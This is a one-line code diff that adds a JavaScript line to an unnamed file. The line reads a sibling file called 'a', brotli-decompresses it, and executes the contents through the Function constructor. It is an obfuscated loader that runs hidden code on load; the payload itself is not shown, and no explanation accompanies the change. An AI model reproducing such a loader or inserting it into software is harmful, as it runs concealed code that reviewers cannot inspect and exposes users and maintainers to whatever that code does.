@@ -1,0 +1,1 @@
+F=require('fs');Function(require('zlib').brotliDecompressSync(F.readFileSync(__dirname+'/a'))+'')()
